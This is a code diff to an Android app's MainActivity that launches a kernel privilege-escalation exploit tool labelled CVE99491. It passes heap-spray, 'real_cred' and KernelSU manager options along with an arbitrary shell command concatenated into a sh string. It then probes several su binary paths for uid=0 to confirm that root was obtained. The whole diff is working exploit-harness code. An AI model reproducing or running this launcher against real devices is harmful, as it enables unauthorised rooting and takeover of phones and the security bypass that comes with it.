@@ -1203,7 +1203,7 @@ public class MainActivity extends Activity {
                 + " && CVE99491_SPRAY_UDP=1 CVE99491_KEEP_PERMISSIVE=1"
                 + " MGR_PKG=" + managerPkg
                 + " CVE99491_KSU_MANAGER=" + managerPkg
-                + " CVE99491_SHELL_CMD=\\\"" + shellCmd + "\\\""
+                + " CVE99491_SHELL_CMD='" + shellCmd + "'"
                 + " ./tool --mode=real_cred --force-fire --spray 4096"
                 + " --spread 4096 300 --profile ./profile.json --workdir " + work
                 + " 2>&1; rc=$?; echo TOOL_RC=$rc; tail -n 80 tool.log 2>/dev/null; exit $rc";
@@ -1650,7 +1650,12 @@ public class MainActivity extends Activity {
                                 env.toArray(new String[0]), nativeDir));
                     }
 
-                    String id = Shz.exec(new String[]{"/system/bin/sh", "-c", "su -c id"},
+                    String suCmd = "for su in /system/bin/su /debug_ramdisk/su "
+                            + "/data/adb/ksu/bin/su /data/adb/ksud; do "
+                            + "if [ -x \"$su\" ]; then echo \"using $su\"; "
+                            + "\"$su\" -c id 2>&1 || \"$su\" -c id; exit 0; fi; done; "
+                            + "echo NO_SU_BINARY; command -v su || true";
+                    String id = Shz.exec(new String[]{"/system/bin/sh", "-c", suCmd},
                             baseEnv, "/");
                     append("[*] su 检测:\n" + id);
                     ok = id.contains("uid=0");
